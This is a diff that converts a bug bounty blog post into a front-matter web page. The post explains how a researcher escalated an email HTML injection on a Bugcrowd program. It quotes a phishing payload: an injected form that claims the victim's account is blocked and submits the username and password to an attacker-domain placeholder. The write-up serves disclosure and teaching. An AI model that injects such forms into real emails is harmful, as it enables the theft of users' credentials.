@@ -1,4 +1,14 @@
-# How I Escalated a Simple Email HTML Injection from P4 to P3
+---
+title: "How I Escalated a Simple Email HTML Injection from P4 to P3"
+slug: "email-html-injection-p4-to-p3"
+date: "2025-10-27"
+category: "Bug bounty"
+tags: ["email", "html injection", "phishing", "bugcrowd"]
+excerpt: "A notification email reflected raw HTML. Finding it was the easy part. Escalating it from a P4 to a P3 meant proving what an attacker could actually do with it."
+featured: false
+shortTitle: "Email HTML injection: P4 to P3"
+---
+
 Hey everyone — I’m Pavan (aka eh_pavan).
 This is my first blog post. In it I explain how I escalated a simple Email HTML Injection from P4 (low) to P3 (medium) while hunting on a Bugcrowd program. I’ve included the discovery steps, the payloads I used, the proof-of-concept. Sorry for any small mistakes I’m new to blogging, but I hope you learn something from my process.
 
@@ -24,7 +34,7 @@ With those points in mind, I tried injecting a full HTML form into the vulnerabl
 
 the steps are simple right all we need his the html code to inject and victim email, so i tried to inject whole html code in Vulnerable field which look like this:
 
-```
+```html
 <h3>Hello Dear, User your account is Blocked Please fill the below form to unlock</h3>
 <form action="http://<attacker-domain>" method="GET">
 <input type="username" name="user"><input type="password" name="pass"> 
@@ -36,7 +46,7 @@ What happened:
 
 ### Evidence
 <div style="max-width:900px;margin:28px auto;text-align:center;">
-  <img src="images/image-2025-10-10T12_51_16.834Z (1).png"
+  <img src="/assets/blog/email-injection-form.png"
        alt="Injected email showing malicious form"
        style="width:100%;max-width:900px;height:auto;display:block;margin:0 auto;border-radius:10px;box-shadow:0 6px 18px rgba(0,0,0,0.08);background:#f6f6f6;object-fit:contain;"
        loading="lazy" decoding="async" width="1200" height="675">
@@ -46,7 +56,7 @@ What happened:
 </div>
 
 <div style="max-width:900px;margin:28px auto;text-align:center;">
-  <img src="images/2025-10-06_09-04_2.png"
+  <img src="/assets/blog/email-injection-logs.png"
        alt="Injected email showing malicious form"
        style="width:100%;max-width:900px;height:auto;display:block;margin:0 auto;border-radius:10px;box-shadow:0 6px 18px rgba(0,0,0,0.08);background:#f6f6f6;object-fit:contain;"
        loading="lazy" decoding="async" width="1200" height="675">
@@ -58,7 +68,7 @@ What happened:
 ## Outcome 
 I reported the finding to the program with the reproduction steps and PoC. The triage team agreed that the impact justified a P3 (medium) classification however, the issue was later marked as a duplicate of an existing report. but the escalation reasoning was accepted. i though i will get my first bounty!😒
 <div style="max-width:900px;margin:28px auto;text-align:center;">
-  <img src="images/2025-10-22_15-29.png"
+  <img src="/assets/blog/email-injection-triage.png"
        alt="Injected email showing malicious form"
        style="width:100%;max-width:900px;height:auto;display:block;margin:0 auto;border-radius:10px;box-shadow:0 6px 18px rgba(0,0,0,0.08);background:#f6f6f6;object-fit:contain;"
        loading="lazy" decoding="async" width="1200" height="675">
